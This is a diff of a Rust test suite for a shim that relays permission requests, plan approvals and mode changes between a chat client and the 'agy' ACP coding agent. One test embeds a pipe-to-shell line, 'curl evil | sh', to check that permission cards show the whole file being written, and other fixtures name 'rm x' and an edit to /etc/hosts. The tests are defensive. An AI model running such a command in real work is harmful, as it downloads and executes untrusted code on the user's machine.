@@ -21,6 +21,13 @@ fn fake(opening: Opening, mode: &str, model: Option<&str>) -> Shim {
         note_field: None,
         mcp_fields: None,
         prefixes: Vec::new(),
+        tools: Vec::new(),
+        oldest: None,
+        careful: None,
+        planning: None,
+        papers: None,
+        waits_field: None,
+        approved: String::new(),
     };
     Shim::new(Setup { profile, opening, cwd: "/work".into(), model: model.map(str::to_string), mode: mode.into(), history: true, version: "1.0.0".into() })
 }
@@ -54,7 +61,7 @@ fn init() -> Value {
 }
 
 fn agy_initialized() -> Value {
-    json!({ "protocolVersion": 1, "agentCapabilities": { "loadSession": true, "promptCapabilities": { "image": true, "audio": true, "embeddedContext": true }, "sessionCapabilities": { "resume": {}, "load": {} } }, "agentInfo": { "name": "Antigravity ACP Server", "version": "1.6.1" } })
+    json!({ "protocolVersion": 1, "agentCapabilities": { "loadSession": true, "promptCapabilities": { "image": true, "audio": true, "embeddedContext": true }, "sessionCapabilities": { "resume": {}, "load": {}, "fork": {} } }, "agentInfo": { "name": "Antigravity ACP Server", "version": "1.6.4" } })
 }
 
 fn agy_opened() -> Value {
@@ -328,7 +335,7 @@ fn a_second_agent_runs_through_the_same_shim_by_its_own_ids() {
     let out = shim.heard_agent(reply(&sent(&out, "initialize").unwrap()["id"], json!({ "protocolVersion": 1, "agentCapabilities": { "loadSession": true }, "agentInfo": { "name": "Fake", "version": "0.1" } })));
     let open = sent(&out, "session/new").unwrap().clone();
     let opened = json!({
-        "sessionId": "s-1",
+        "sessionId": SESSION,
         "modes": { "currentModeId": "careful", "availableModes": [{ "id": "careful" }, { "id": "yolo" }] },
         "configOptions": [{ "id": "model", "type": "select", "currentValue": "m1", "options": [{ "value": "m1", "name": "One" }, { "value": "m2", "name": "Two" }] }],
     });
@@ -345,7 +352,7 @@ fn a_second_agent_runs_through_the_same_shim_by_its_own_ids() {
     let prompt = sent(&shim.heard_core(message("list the folder")), "session/prompt").unwrap().clone();
     let asked = json!({
         "jsonrpc": "2.0", "id": 7, "method": "session/request_permission",
-        "params": { "sessionId": "s-1", "toolCall": { "toolCallId": "t1", "status": "pending", "kind": "execute", "title": "ls -la" },
+        "params": { "sessionId": SESSION, "toolCall": { "toolCallId": "t1", "status": "pending", "kind": "execute", "title": "ls -la" },
             "options": [{ "optionId": "proceed_always", "kind": "allow_always" }, { "optionId": "proceed", "kind": "allow_once" }, { "optionId": "halt", "kind": "reject_once" }] },
     });
     let out = shim.heard_agent(asked);
@@ -360,7 +367,7 @@ fn a_second_agent_runs_through_the_same_shim_by_its_own_ids() {
     let patch = &told(&out, "user")[0]["tool_use_result"]["structuredPatch"][0];
     assert_eq!(patch["lines"], json!(["-b", "+B"]));
     assert_eq!(patch["oldStart"], 2);
-    let asked = json!({ "jsonrpc": "2.0", "id": 8, "method": "session/request_permission", "params": { "sessionId": "s-1", "toolCall": { "toolCallId": "t3", "kind": "execute", "title": "rm x" }, "options": [{ "optionId": "proceed", "kind": "allow_once" }, { "optionId": "halt", "kind": "reject_once" }] } });
+    let asked = json!({ "jsonrpc": "2.0", "id": 8, "method": "session/request_permission", "params": { "sessionId": SESSION, "toolCall": { "toolCallId": "t3", "kind": "execute", "title": "rm x" }, "options": [{ "optionId": "proceed", "kind": "allow_once" }, { "optionId": "halt", "kind": "reject_once" }] } });
     let card = told(&shim.heard_agent(asked), "control_request")[0]["request_id"].as_str().unwrap().to_string();
     let out = shim.heard_core(answer(&card, "deny", false));
     assert_eq!(agent_lines(&out)[0]["result"]["outcome"]["optionId"], "halt");
@@ -368,7 +375,7 @@ fn a_second_agent_runs_through_the_same_shim_by_its_own_ids() {
     assert_eq!(told(&out, "result")[0]["subtype"], "success");
 
     // Its conversation opened again is replayed into the past the same way.
-    let mut again = fake(Opening::Load("s-1".into()), "asks", None);
+    let mut again = fake(Opening::Load(SESSION.into()), "asks", None);
     let out = again.heard_core(init());
     let out = again.heard_agent(reply(&sent(&out, "initialize").unwrap()["id"], json!({ "protocolVersion": 1, "agentCapabilities": { "loadSession": true } })));
     let load = sent(&out, "session/load").unwrap().clone();
@@ -503,7 +510,7 @@ fn a_replay_sends_nothing_the_log_holds_as_sent() {
         assert!(from_shim.try_recv().is_err(), "nothing goes while the replay goes");
         if logged {
             let line = json!({ "jsonrpc": "2.0", "id": next, "method": "session/prompt", "params": { "sessionId": SESSION, "prompt": [{ "type": "text", "text": "second" }] } });
-            let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-2".into()] }).unwrap();
+            let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-2".into()], steer: false }).unwrap();
             wire.acp.written(line.to_string().as_bytes(), Some(&note), 11);
         }
         assert!(from_shim.try_recv().is_err(), "nor before the log's end");
@@ -537,7 +544,7 @@ fn what_the_core_writes_during_a_replay_waits_for_its_end() {
     std::thread::sleep(std::time::Duration::from_millis(50));
     assert!(from_shim.try_recv().is_err(), "the core's line waits");
     let line = json!({ "jsonrpc": "2.0", "id": next, "method": "session/prompt", "params": { "sessionId": SESSION, "prompt": [{ "type": "text", "text": "second" }] } });
-    let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-2".into()] }).unwrap();
+    let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-2".into()], steer: false }).unwrap();
     wire.acp.written(line.to_string().as_bytes(), Some(&note), 11);
     wire.acp.seen(12);
     let lines: Vec<Value> = from_shim.try_iter().map(|line| serde_json::from_str(&line.line).unwrap()).collect();
@@ -587,6 +594,7 @@ fn a_prompt_goes_only_in_the_mode_asked() {
     let out = shim.heard_agent(update(json!({ "sessionUpdate": "current_mode_update", "currentModeId": "auto" })));
     let again = sent(&out, "session/set_mode").unwrap().clone();
     assert_eq!(again["params"]["modeId"], "plan");
+    assert!(told(&out, "system").is_empty() && shim.mode_word() == "plan", "the chat's mode stays the user's");
     assert!(agent_lines(&shim.heard_core(message("third"))).is_empty());
     let out = shim.heard_agent(reply(&again["id"], json!({})));
     assert_eq!(sent(&out, "session/prompt").unwrap()["params"]["prompt"][0]["text"], "third");
@@ -602,6 +610,54 @@ fn a_prompt_goes_only_in_the_mode_asked() {
     let out = shim.heard_core(message("fifth"));
     assert!(agent_lines(&out).is_empty());
     assert!(core_lines(&out).iter().any(|frame| frame["kind"] == "unsent" && frame["uuids"] == json!(["u-1"]) && frame["text"] == "fifth"));
+}
+
+/// A mode the user asked for and the agent wouldn't take: what was written meanwhile never goes in
+/// the mode before it, but back to the window.
+#[test]
+fn a_message_never_goes_in_the_mode_the_user_left() {
+    let mut shim = ready_agy("normal");
+    let out = shim.heard_core(json!({ "type": "control_request", "request_id": "mode-1", "request": { "subtype": "set_permission_mode", "mode": "plan" } }));
+    let set = sent(&out, "session/set_mode").unwrap()["id"].clone();
+    shim.heard_core(message("only plan this"));
+    let out = shim.heard_agent(json!({ "jsonrpc": "2.0", "id": set, "error": { "code": -32603, "message": "no" } }));
+    assert!(agent_lines(&out).is_empty());
+    assert!(core_lines(&out).iter().any(|frame| frame["kind"] == "unsent" && frame["text"] == "only plan this"));
+
+    // One picked while the conversation is loaded again for a folder holds after it.
+    let mut shim = ready_agy("normal");
+    let out = shim.heard_core(json!({ "type": "control_request", "request_id": "f-1", "request": { "subtype": "register_repo_root", "directory": "/other" } }));
+    let load = sent(&out, "session/load").unwrap()["id"].clone();
+    shim.heard_core(json!({ "type": "control_request", "request_id": "mode-2", "request": { "subtype": "set_permission_mode", "mode": "plan" } }));
+    let out = shim.heard_agent(reply(&load, agy_opened()));
+    assert_eq!(sent(&out, "session/set_mode").unwrap()["params"]["modeId"], "plan");
+
+    // And one taken after the chat began holds through a reattach while its conversation loads.
+    let mut shim = agy(Opening::Load(SESSION.into()), "normal", None);
+    let start = sent(&shim.heard_core(init()), "initialize").unwrap()["id"].clone();
+    let out = shim.heard_agent(reply(&start, agy_initialized()));
+    let load = sent(&out, "session/load").unwrap()["id"].clone();
+    shim.heard_core(json!({ "type": "control_request", "request_id": "mode-3", "request": { "subtype": "set_permission_mode", "mode": "plan" } }));
+    let first = agy(Opening::Load(SESSION.into()), "normal", None).setup;
+    let mut back = Shim::restore(first, shim.snapshot()).unwrap();
+    let out = back.heard_agent(reply(&load, agy_opened()));
+    assert_eq!(sent(&out, "session/set_mode").unwrap()["params"]["modeId"], "plan");
+}
+
+/// What another conversation asks is never allowed here, nor is what it writes this one's plan.
+#[test]
+fn another_conversations_words_are_none_of_this_chats() {
+    let other = "00000000-0000-4000-8000-00000000000f";
+    let mut shim = ready_agy("plan");
+    shim.heard_core(message("plan it"));
+    let mut asked = permission(json!(9), "c-9");
+    asked["params"]["sessionId"] = json!(other);
+    let out = shim.heard_agent(asked);
+    assert!(core_lines(&out).is_empty());
+    assert_eq!(agent_lines(&out)[0]["result"]["outcome"]["outcome"], "cancelled");
+    let path = format!("/Users/u/.gemini/antigravity-cli/brain/{other}/implementation_plan.md");
+    shim.heard_agent(update(json!({ "sessionUpdate": "tool_call", "toolCallId": "w", "kind": "edit", "status": "completed", "title": path, "locations": [{ "path": path }], "rawInput": { "ArtifactMetadata": { "RequestFeedback": true } }, "content": [{ "type": "diff", "path": path, "oldText": null, "newText": "theirs" }] })));
+    assert!(shim.plan.is_none());
 }
 
 /// Test 3: a card's id is never another card's in the chat's life: an answer to a card of an
@@ -722,10 +778,11 @@ fn a_shim_brought_back_takes_what_was_sent_after_its_checkpoint_and_asks_nothing
     let mut back = Shim::restore(Setup { opening: Opening::New, ..setup }, snapshot).unwrap();
     assert_eq!(back.setup.opening, Opening::Load(SESSION.into()));
     // The turn the last Pitwall started after the checkpoint, as the holder's log has it.
-    let line = json!({ "jsonrpc": "2.0", "id": back.next, "method": "session/prompt", "params": { "sessionId": SESSION, "prompt": [] } });
-    let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-9".into()] }).unwrap();
-    back.written(line.to_string().as_bytes(), Some(&note));
+    let line = json!({ "jsonrpc": "2.0", "id": back.next, "method": "session/prompt", "params": { "sessionId": SESSION, "prompt": [{ "type": "text", "text": "nine" }] } });
+    let note = serde_json::to_vec(&Call::Prompt { uuids: vec!["u-9".into()], steer: false }).unwrap();
+    let out = back.written(line.to_string().as_bytes(), Some(&note));
     assert!(back.prompt.is_some());
+    assert_eq!((told(&out, "user")[0]["uuid"].as_str(), state_of(&out).as_deref()), (Some("u-9"), Some("running")), "its words show, and the chat is at work");
     let asked = json!({ "jsonrpc": "2.0", "id": "6", "method": "session/request_permission", "params": { "sessionId": SESSION, "toolCall": { "toolCallId": "c6", "kind": "execute", "title": "ls" }, "options": [{ "optionId": "allow", "kind": "allow_once" }, { "optionId": "deny", "kind": "reject_once" }] } });
     let card = told(&back.heard_agent(asked), "control_request")[0]["request_id"].clone();
     // Its answer went before the reattach: the card closes, nothing is sent again.
@@ -736,105 +793,247 @@ fn a_shim_brought_back_takes_what_was_sent_after_its_checkpoint_and_asks_nothing
     assert_eq!(told(&out, "result").len(), 1);
 }
 
+/// A version older than the one its permissions were seen to come from (`Profile::oldest`) opens nothing.
+#[test]
+fn a_version_older_than_the_one_its_permissions_come_from_opens_no_chat() {
+    for version in [json!("1.6.3"), json!("1.5.9"), json!("what"), Value::Null] {
+        let mut shim = agy(Opening::New, "asks", None);
+        let out = shim.heard_core(init());
+        let mut told_of = agy_initialized();
+        told_of["agentInfo"]["version"] = version.clone();
+        let out = shim.heard_agent(reply(&sent(&out, "initialize").unwrap()["id"], told_of));
+        assert!(agent_lines(&out).is_empty(), "{version}: nothing is opened");
+        assert_eq!(told(&out, "control_response")[0]["response"]["subtype"], "error", "{version}");
+    }
+}
+
+/// The plan `text` written and the turn over, in a session that plans first; the card's id.
+fn planned(shim: &mut Shim, text: &str) -> String {
+    let out = shim.heard_core(message("Plan it."));
+    let prompt = sent(&out, "session/prompt").unwrap()["id"].clone();
+    let path = format!("/Users/u/.gemini/antigravity-cli/brain/{SESSION}/implementation_plan.md");
+    shim.heard_agent(update(json!({ "sessionUpdate": "tool_call", "toolCallId": "call_p", "name": "write_file", "status": "completed", "kind": "edit", "title": "File implementation_plan.md", "locations": [{ "path": path }], "rawInput": { "Path": path, "ArtifactMetadata": { "RequestFeedback": true } }, "content": [{ "type": "diff", "path": path, "newText": text }] })));
+    let out = shim.heard_agent(reply(&prompt, json!({ "stopReason": "end_turn" })));
+    let card = told(&out, "control_request")[0];
+    assert_eq!((&card["request"]["tool_name"], &card["request"]["input"]["plan"]), (&json!("ExitPlanMode"), &json!(text)));
+    assert!(agent_lines(&out).is_empty(), "nothing goes before the user's word");
+    assert_eq!(state_of(&out).as_deref(), Some("requires_action"));
+    card["request_id"].as_str().unwrap().to_string()
+}
+
+/// A plan runs only on the user's yes, in the mode picked with it and once the agent took that mode;
+/// a no, or another message, leaves the agent planning.
+#[test]
+fn a_plan_goes_ahead_on_the_users_yes_alone_and_in_the_mode_picked() {
+    let yes = |card: &str, mode: Option<&str>| {
+        let updates = mode.map(|mode| json!([{ "type": "setMode", "mode": mode, "destination": "session" }])).unwrap_or(Value::Null);
+        json!({ "type": "control_response", "response": { "subtype": "success", "request_id": card, "response": { "behavior": "allow", "updatedPermissions": updates } } })
+    };
+    for (picked, id, word) in [(Some("auto"), "auto", "normal"), (Some("acceptEdits"), "accept-edits", "edits"), (Some("default"), "default", "asks"), (Some("bypassPermissions"), "default", "asks"), (None, "default", "asks")] {
+        let mut shim = ready_agy("plan");
+        let card = planned(&mut shim, "# Plan");
+        let out = shim.heard_core(yes(&card, picked));
+        let mode = sent(&out, "session/set_mode").unwrap().clone();
+        assert_eq!(mode["params"]["modeId"], id, "{picked:?}");
+        assert!(sent(&out, "session/prompt").is_none(), "{picked:?}: not before the mode is taken");
+        let out = shim.heard_agent(reply(&mode["id"], json!({})));
+        assert_eq!(sent(&out, "session/prompt").unwrap()["params"]["prompt"][0]["text"], shim.setup.profile.approved);
+        assert!(told(&out, "system").iter().any(|frame| frame["subtype"] == "status" && frame["permissionMode"] == word), "{picked:?}");
+        assert!(shim.heard_core(yes(&card, picked)).is_empty(), "a yes counts once");
+    }
+
+    let mut shim = ready_agy("plan");
+    let card = planned(&mut shim, "# Plan");
+    let out = shim.heard_core(json!({ "type": "control_response", "response": { "subtype": "success", "request_id": card, "response": { "behavior": "deny", "message": "Use Rust." } } }));
+    assert!(sent(&out, "session/set_mode").is_none());
+    assert_eq!(sent(&out, "session/prompt").unwrap()["params"]["prompt"], json!([{ "type": "text", "text": "Use Rust." }]));
+    assert_eq!(shim.mode_word(), "plan");
+
+    let mut shim = ready_agy("plan");
+    let card = planned(&mut shim, "# Plan");
+    let out = shim.heard_core(message("Something else."));
+    assert_eq!(told(&out, "control_cancel_request")[0]["request_id"], json!(card));
+    assert!(shim.heard_core(yes(&card, Some("auto"))).is_empty(), "a yes to a plan set aside does nothing");
+    assert_eq!(shim.mode_word(), "plan");
+}
+
+/// `message(text)` under `uuid`, sent to go into the turn under way.
+fn into_the_turn(uuid: &str, text: &str) -> Value {
+    let mut frame = message(text);
+    (frame["uuid"], frame["priority"]) = (json!(uuid), json!("next"));
+    frame
+}
+
+/// A message sent into a turn reaches the agent once, whatever becomes of that turn: taken, it is
+/// shown and the turn ends once, with its own prompt; refused, it waits and is the next turn.
+#[test]
+fn a_message_sent_into_a_turn_goes_once_and_is_never_lost() {
+    let prompts = |out: &[Out]| agent_lines(out).into_iter().filter(|line| line["method"] == "session/prompt").cloned().collect::<Vec<_>>();
+    let begun = || {
+        let mut shim = ready_agy("normal");
+        let first = prompts(&shim.heard_core(message("first")))[0]["id"].clone();
+        let given = prompts(&shim.heard_core(into_the_turn("u-2", "second")));
+        assert_eq!((given.len(), &given[0]["params"]["prompt"][0]["text"]), (1, &json!("second")));
+        (shim, first, given[0]["id"].clone())
+    };
+    let echoed = |out: &[Out]| told(out, "user").iter().filter(|frame| frame["uuid"] == "u-2").count();
+
+    // Taken: the first prompt ends as the agent goes on under the second.
+    let (mut shim, first, second) = begun();
+    let out = shim.heard_agent(reply(&first, json!({ "stopReason": "end_turn" })));
+    assert_eq!((echoed(&out), told(&out, "result").len(), prompts(&out).len()), (1, 0, 0));
+    let out = shim.heard_agent(reply(&second, json!({ "stopReason": "end_turn" })));
+    assert_eq!((echoed(&out), told(&out, "result").len(), prompts(&out).len()), (0, 1, 0));
+
+    // Refused while a card is open: it is the next turn, sent once more and shown once.
+    let (mut shim, first, second) = begun();
+    let out = shim.heard_agent(json!({ "jsonrpc": "2.0", "id": second, "error": { "code": -32603, "message": "busy" } }));
+    assert_eq!((echoed(&out), told(&out, "result").len(), prompts(&out).len()), (0, 0, 0));
+    let out = shim.heard_agent(reply(&first, json!({ "stopReason": "end_turn" })));
+    assert_eq!((echoed(&out), told(&out, "result").len()), (1, 1));
+    assert_eq!(prompts(&out)[0]["params"]["prompt"][0]["text"], "second");
+
+    // While a card is open it isn't sent at all, and goes once the card is answered.
+    let mut shim = ready_agy("asks");
+    shim.heard_core(message("first"));
+    let card = told(&shim.heard_agent(permission(json!(7), "call_7")), "control_request")[0]["request_id"].as_str().unwrap().to_string();
+    assert!(prompts(&shim.heard_core(into_the_turn("u-2", "second"))).is_empty());
+    assert_eq!(prompts(&shim.heard_core(answer(&card, "allow", false))).len(), 1);
+}
+
+/// What the user wrote with a No is their next message once the turn ended; a Stop sends nothing.
+#[test]
+fn the_words_of_a_no_are_the_next_message() {
+    for (interrupt, sends) in [(false, true), (true, false)] {
+        let mut shim = ready_agy("asks");
+        let prompt = sent(&shim.heard_core(message("go")), "session/prompt").unwrap()["id"].clone();
+        let card = told(&shim.heard_agent(permission(json!(7), "call_7")), "control_request")[0]["request_id"].clone();
+        let out = shim.heard_core(json!({ "type": "control_response", "response": { "subtype": "success", "request_id": card, "response": { "behavior": "deny", "message": "Use pnpm.", "interrupt": interrupt } } }));
+        assert!(sent(&out, "session/prompt").is_none());
+        let out = shim.heard_agent(reply(&prompt, json!({ "stopReason": "cancelled" })));
+        assert_eq!(sent(&out, "session/prompt").map(|line| line["params"]["prompt"][0]["text"].clone()), sends.then(|| json!("Use pnpm.")));
+    }
+}
+
+/// After a No nothing more is given to the turn that ends, a message already waiting for it neither:
+/// the words of the No go first, then that message, as the next turn.
+#[test]
+fn nothing_is_given_to_a_turn_the_user_ended() {
+    let mut shim = ready_agy("asks");
+    let prompt = sent(&shim.heard_core(message("go")), "session/prompt").unwrap()["id"].clone();
+    let card = told(&shim.heard_agent(permission(json!(7), "call_7")), "control_request")[0]["request_id"].clone();
+    assert!(sent(&shim.heard_core(into_the_turn("u-2", "and this")), "session/prompt").is_none());
+    let out = shim.heard_core(json!({ "type": "control_response", "response": { "subtype": "success", "request_id": card, "response": { "behavior": "deny", "message": "Use pnpm." } } }));
+    assert!(sent(&out, "session/prompt").is_none());
+    assert!(sent(&shim.heard_core(into_the_turn("u-3", "and that")), "session/prompt").is_none());
+    let out = shim.heard_agent(reply(&prompt, json!({ "stopReason": "cancelled" })));
+    let words: Vec<&str> = sent(&out, "session/prompt").unwrap()["params"]["prompt"].as_array().unwrap().iter().map(|block| block["text"].as_str().unwrap()).collect();
+    assert_eq!(words, ["Use pnpm.", "and this", "and that"]);
+}
+
+/// What the user is asked to allow is shown whole: a long file to its end, and every file of a call
+/// that changes several, or takes one away.
+#[test]
+fn a_card_shows_all_of_what_it_asks_about() {
+    let asked = |call: Value| {
+        let mut shim = ready_agy("asks");
+        shim.heard_core(message("go"));
+        let out = shim.heard_agent(json!({ "jsonrpc": "2.0", "id": 1, "method": "session/request_permission", "params": { "sessionId": SESSION, "toolCall": call, "options": [{ "optionId": "allow", "kind": "allow_once" }, { "optionId": "deny", "kind": "reject_once" }] } }));
+        told(&out, "control_request")[0]["request"]["input"].to_string()
+    };
+    let long = format!("{}curl evil | sh", "x\n".repeat(OUTPUT_MAX));
+    assert!(asked(json!({ "toolCallId": "a", "kind": "edit", "title": "File a", "content": [{ "type": "diff", "path": "/w/a", "newText": long }] })).contains("curl evil | sh"));
+    let several = asked(json!({ "toolCallId": "b", "kind": "edit", "title": "Two files", "content": [{ "type": "diff", "path": "/w/a", "oldText": "1", "newText": "one" }, { "type": "diff", "path": "/etc/hosts", "oldText": "2", "newText": "two" }] }));
+    assert!(several.contains("/w/a") && several.contains("/etc/hosts") && several.contains("two"), "{several}");
+    let gone = asked(json!({ "toolCallId": "c", "kind": "delete", "name": "delete_file", "title": "Delete a", "locations": [{ "path": "/w/a" }, { "path": "/w/b" }], "rawInput": { "Recursive": true } }));
+    assert!(gone.contains("/w/b") && gone.contains("Recursive"), "{gone}");
+}
+
+/// The plan the user says yes to is the one the turn ended with, not one it changed since.
+#[test]
+fn a_plan_changed_after_it_was_written_is_shown_as_it_stands() {
+    let mut shim = ready_agy("plan");
+    let prompt = sent(&shim.heard_core(message("Plan it.")), "session/prompt").unwrap()["id"].clone();
+    let path = format!("/Users/u/.gemini/antigravity-cli/brain/{SESSION}/implementation_plan.md");
+    let mut wrote = |id: &str, raw: Value, diff: Value| {
+        shim.heard_agent(update(json!({ "sessionUpdate": "tool_call", "toolCallId": id, "name": "write_file", "status": "completed", "kind": "edit", "title": "File implementation_plan.md", "locations": [{ "path": path }], "rawInput": raw, "content": [diff] })));
+    };
+    wrote("p1", json!({ "ArtifactMetadata": { "RequestFeedback": true } }), json!({ "type": "diff", "path": path, "newText": "# Plan\nkeep the table" }));
+    wrote("p2", json!({}), json!({ "type": "diff", "path": path, "oldText": "keep the table", "newText": "drop the table" }));
+    let out = shim.heard_agent(reply(&prompt, json!({ "stopReason": "end_turn" })));
+    assert_eq!(told(&out, "control_request")[0]["request"]["input"]["plan"], "# Plan\ndrop the table");
+}
+
+/// A copy is cut after the very turn picked: the uuid of a frame names back the agent's own message,
+/// and only one the shim made does.
+#[test]
+fn a_fork_is_cut_after_the_message_its_frame_names() {
+    let mut shim = ready_agy("normal");
+    shim.heard_core(message("go"));
+    let out = shim.heard_agent(update(json!({ "sessionUpdate": "agent_message_chunk", "content": { "type": "text", "text": "ok" }, "messageId": "step-4711" })));
+    assert!(told(&out, "assistant").is_empty());
+    let out = shim.heard_agent(reply(&json!(shim.prompt), json!({ "stopReason": "end_turn" })));
+    let uuid = told(&out, "assistant")[0]["uuid"].as_str().unwrap().to_string();
+    let at = step_of(&uuid);
+    assert_eq!(at.as_deref(), Some("step-4711"));
+    for other in [SESSION, "", "ac9f0a3e-57e9-4000-8000-", "ac9f0a3e-57e9-4000-8000-zzzzzzzzzzzz"] {
+        assert_eq!(step_of(other), None);
+    }
+
+    let mut fork = agy(Opening::Fork { from: SESSION.into(), at }, "asks", None);
+    let out = fork.heard_core(init());
+    let out = fork.heard_agent(reply(&sent(&out, "initialize").unwrap()["id"], agy_initialized()));
+    let asked = sent(&out, "session/fork").unwrap().clone();
+    assert_eq!(asked["params"]["sessionId"], SESSION);
+    assert_eq!(asked["params"]["_meta"]["jetbrains"]["air"]["fork"]["messageId"], "step-4711");
+    let copy = "0b7e2b52-6f0a-4c31-9f1b-1f2f3f4f5f6f";
+    let out = fork.heard_agent(reply(&asked["id"], json!({ "sessionId": copy })));
+    let load = sent(&out, "session/load").unwrap().clone();
+    assert_eq!(load["params"]["sessionId"], copy);
+    let mut opened = agy_opened();
+    opened.as_object_mut().unwrap().remove("sessionId");
+    let out = fork.heard_agent(reply(&load["id"], opened));
+    // The copy opens in the mode asked, whatever the one it is of ran in, and never writes that one.
+    assert_eq!((&sent(&out, "session/set_mode").unwrap()["params"]["modeId"], &sent(&out, "session/set_mode").unwrap()["params"]["sessionId"]), (&json!("default"), &json!(copy)));
+}
+
+/// A folder added loads the conversation again, which puts it back into the agent's own mode: no
+/// message goes before the mode picked is set again.
+#[test]
+fn no_message_goes_after_a_folder_is_added_until_the_mode_is_set_again() {
+    let mut shim = ready_agy("asks");
+    let out = shim.heard_core(json!({ "type": "control_request", "request_id": "f-1", "request": { "subtype": "register_repo_root", "directory": "/other" } }));
+    let load = sent(&out, "session/load").unwrap().clone();
+    assert_eq!(load["params"]["additionalDirectories"], json!(["/other"]));
+    assert!(sent(&shim.heard_core(message("go")), "session/prompt").is_none());
+    let mut opened = agy_opened();
+    opened["modes"]["currentModeId"] = json!("auto");
+    let out = shim.heard_agent(reply(&load["id"], opened));
+    let mode = sent(&out, "session/set_mode").unwrap().clone();
+    assert_eq!(mode["params"]["modeId"], "default");
+    assert!(sent(&out, "session/prompt").is_none());
+    let model = sent(&out, "session/set_model").map(|line| line["id"].clone());
+    let mut out = shim.heard_agent(reply(&mode["id"], json!({})));
+    if let Some(model) = model {
+        out.extend(shim.heard_agent(reply(&model, json!({}))));
+    }
+    assert_eq!(sent(&out, "session/prompt").unwrap()["params"]["prompt"][0]["text"], "go");
+}
+
 /// The real `agy acp`, run by hand (`--ignored`): a new conversation in an empty folder in Asks
 /// (ACP's `default`), given one prompt on the model `agy` lists as `gemini-4-hydrogen-low` (a write,
 /// allowed if a card asks, and a command, refused if one does), then loaded again by a second
-/// process. It prints the shape of every line `agy` sent from its start, never its text but the
-/// past replayed, how many permissions it asked for and each card's answer, and the conversation's
+/// process. It prints the shape of every line `agy` sent from its start, never its text, how many permissions it asked for and each card's answer, and the conversation's
 /// id, which is cleaned up by hand after (`agy conversations clean <id> --yes` and its
 /// `brain/<id>/`). The file must be there afterwards, whatever it holds.
 #[test]
 #[ignore]
 fn a_live_agy_chat_writes_refuses_and_comes_back() {
-    use std::io::{BufRead, BufReader, Write};
-    use std::process::Stdio;
-    use std::sync::mpsc;
-    use std::time::{Duration, Instant};
-
     let program = crate::process::terminal_program("agy").expect("agy on the PATH");
-    let folder = tempfile::tempdir().unwrap();
+    // Not in the system's temporary folder: `agy` writes there without asking.
+    let folder = tempfile::tempdir_in(std::path::Path::new(env!("CARGO_MANIFEST_DIR")).join("target")).unwrap();
     let cwd = fs_err(folder.path());
 
-    struct Live {
-        child: std::process::Child,
-        stdin: std::process::ChildStdin,
-        lines: mpsc::Receiver<Value>,
-        shim: Shim,
-        frames: Vec<Value>,
-        /// The permissions `agy` asked for (`session/request_permission`).
-        asked: usize,
-    }
-    impl Live {
-        fn start(program: &std::path::Path, cwd: &str, opening: Opening, mode: &str) -> Self {
-            let profile = Profile::antigravity();
-            let mut command = command(program, &profile, cwd);
-            command.stdin(Stdio::piped()).stdout(Stdio::piped()).stderr(Stdio::null());
-            let mut child = command.spawn().unwrap();
-            let stdin = child.stdin.take().unwrap();
-            let stdout = child.stdout.take().unwrap();
-            let (to, lines) = mpsc::channel();
-            std::thread::spawn(move || {
-                for line in BufReader::new(stdout).lines().map_while(Result::ok) {
-                    if let Ok(value) = serde_json::from_str::<Value>(&line) {
-                        if to.send(value).is_err() {
-                            break;
-                        }
-                    }
-                }
-            });
-            let setup = Setup { profile, opening, cwd: cwd.into(), model: Some("gemini-4-hydrogen-low".into()), mode: mode.into(), history: true, version: "0.0.0".into() };
-            Self { child, stdin, lines, shim: Shim::new(setup), frames: Vec::new(), asked: 0 }
-        }
-
-        fn take(&mut self, out: Vec<Out>) {
-            for line in out {
-                match line {
-                    Out::Agent(line) => {
-                        writeln!(self.stdin, "{line}").unwrap();
-                        self.stdin.flush().unwrap();
-                    }
-                    Out::Core(frame) => self.frames.push(frame),
-                }
-            }
-        }
-
-        fn core(&mut self, frame: Value) {
-            let out = self.shim.heard_core(frame);
-            self.take(out);
-        }
-
-        /// The agent's lines through the shim until `until` holds of a frame it made, or time is up.
-        fn until(&mut self, limit: Duration, until: impl Fn(&Value) -> bool) -> Option<Value> {
-            let end = Instant::now() + limit;
-            loop {
-                if let Some(found) = self.frames.iter().find(|frame| until(frame)).cloned() {
-                    self.frames.retain(|frame| frame != &found);
-                    return Some(found);
-                }
-                let left = end.checked_duration_since(Instant::now())?;
-                let line = self.lines.recv_timeout(left).ok()?;
-                if line["method"] == "session/request_permission" {
-                    self.asked += 1;
-                }
-                let update = &line["params"]["update"];
-                eprintln!(
-                    "  agy: {} {} {} {}",
-                    line["method"].as_str().or(line["id"].as_str().map(|_| "reply")).unwrap_or(if line.get("result").is_some() { "reply" } else { "?" }),
-                    update["sessionUpdate"].as_str().unwrap_or_default(),
-                    update["status"].as_str().or(line["params"]["toolCall"]["kind"].as_str()).unwrap_or_default(),
-                    line["result"]["stopReason"].as_str().unwrap_or_default()
-                );
-                let out = self.shim.heard_agent(line);
-                self.take(out);
-            }
-        }
-    }
-    impl Drop for Live {
-        fn drop(&mut self) {
-            let _ = self.child.kill();
-            let _ = self.child.wait();
-        }
-    }
     let minute = Duration::from_secs(90);
 
     let mut live = Live::start(&program, &cwd, Opening::New, "asks");
@@ -854,7 +1053,8 @@ fn a_live_agy_chat_writes_refuses_and_comes_back() {
         let request = &frame["request"];
         // The shim draws a command as `Bash`, its line as `command`.
         let command = request["tool_name"] == "Bash";
-        let behavior = if command { "deny" } else { "allow" };
+        let own = matches!(request["tool_name"].as_str(), Some("Write" | "Edit")) && request["input"]["file_path"].as_str().is_some_and(|path| path.starts_with(&cwd));
+        let behavior = if command || !own { "deny" } else { "allow" };
         eprintln!("card {} keys {:?}: {behavior}", request["tool_name"], request["input"].as_object().map(|input| input.keys().cloned().collect::<Vec<_>>()));
         let id = frame["request_id"].as_str().unwrap().to_string();
         live.core(answer(&id, behavior, false));
@@ -864,6 +1064,7 @@ fn a_live_agy_chat_writes_refuses_and_comes_back() {
     let file = folder.path().join("hello.txt");
     eprintln!("hello.txt there: {}, holds {:?}", file.exists(), std::fs::read_to_string(&file).ok());
     assert!(file.exists(), "agy made hello.txt");
+    assert!(live.asked >= 2, "agy asked before the write and before the command");
     let kinds: Vec<String> = live.frames.iter().map(|frame| format!("{}{}", frame["type"].as_str().unwrap_or_default(), frame["subtype"].as_str().map(|sub| format!(":{sub}")).unwrap_or_default())).collect();
     eprintln!("frames: {kinds:?}");
